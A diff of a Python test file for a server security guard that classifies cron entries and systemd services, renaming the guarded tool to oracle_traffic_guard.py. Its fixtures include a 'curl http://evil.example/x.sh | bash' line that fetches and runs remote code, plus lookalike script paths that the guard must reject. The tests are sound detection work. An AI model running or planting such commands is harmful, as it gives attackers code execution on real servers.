@@ -715,12 +715,12 @@ class TestM7GuardAndL1L6(unittest.TestCase):
     def test_l1_usr_bin_python3_line_is_known_good(self):
         fn = self._guard_fns("is_known_good_line")
         line = ("*/10 * * * * /usr/bin/python3 "
-                "/usr/local/bin/oracle_traffic_ultimate.py check")
+                "/usr/local/bin/oracle_traffic_guard.py check")
         r = self._run_guard(fn + f'\nis_known_good_line "{line}"\n')
         self.assertEqual(r.returncode, 0, r.stdout + r.stderr)
         # 裸 python3 写法仍认。
         line2 = ("*/10 * * * * python3 "
-                 "/usr/local/bin/oracle_traffic_ultimate.py check")
+                 "/usr/local/bin/oracle_traffic_guard.py check")
         r = self._run_guard(fn + f'\nis_known_good_line "{line2}"\n')
         self.assertEqual(r.returncode, 0)
 
@@ -758,7 +758,7 @@ class TestM7GuardAndL1L6(unittest.TestCase):
         # 以前整段被抑制（suspicious=0），现在必须判可疑。
         added = ("*/10 * * * * root curl http://evil.example/x.sh | bash\n"
                  "*/10 * * * * root /usr/local/bin/vps_security_guard.sh "
-                 "# oracle_traffic_ultimate.py")
+                 "# oracle_traffic_guard.py")
         r = self._run_gate(added)
         self.assertEqual(r.returncode, 0, r.stderr)
         self.assertIn("SUSPICIOUS=1", r.stdout)
@@ -793,7 +793,7 @@ class TestM7GuardAndL1L6(unittest.TestCase):
         r = _run_bash(harness)
         self.assertIn("RC=1", r.stdout, r.stderr)
         # 可疑服务：ExecStart 里 curl|bash，纵使行尾提到工具名也判可疑。
-        harness = (stub + fns + '\nEXEC_LINES="ExecStart=/bin/bash -c \'curl http://evil.example/x.sh | bash\' # oracle_traffic_ultimate.py"\n'
+        harness = (stub + fns + '\nEXEC_LINES="ExecStart=/bin/bash -c \'curl http://evil.example/x.sh | bash\' # oracle_traffic_guard.py"\n'
                    'check_new_service x; echo "RC=$?"\n')
         r = _run_bash(harness)
         self.assertIn("RC=0", r.stdout, r.stdout + r.stderr)
@@ -1081,7 +1081,7 @@ class TestBatch5GuardTemplate(unittest.TestCase):
             "0 4 * * * /usr/local/bin/evil-vps_security_guard.sh",
             "0 4 * * * /usr/local/bin/x-vps_security_guard.sh",
             "0 4 * * * /usr/local/bin/sub/vps_security_guard.sh",
-            "0 4 * * * /usr/local/bin/evil-oracle_traffic_ultimate.py",
+            "0 4 * * * /usr/local/bin/evil-oracle_traffic_guard.py",
         ):
             r = self._check(line)
             self.assertIn("REJECT", r.stdout, line)
@@ -1090,7 +1090,7 @@ class TestBatch5GuardTemplate(unittest.TestCase):
         for line in (
             "0 4 * * * /usr/local/bin/vps_security_guard.sh",
             "*/10 * * * * /usr/bin/python3 "
-            "/usr/local/bin/oracle_traffic_ultimate.py check",
+            "/usr/local/bin/oracle_traffic_guard.py check",
             "/usr/local/bin/vps_security_guard.sh",
             "/usr/bin/python3 /usr/local/bin/mail_forwarder.py",
         ):
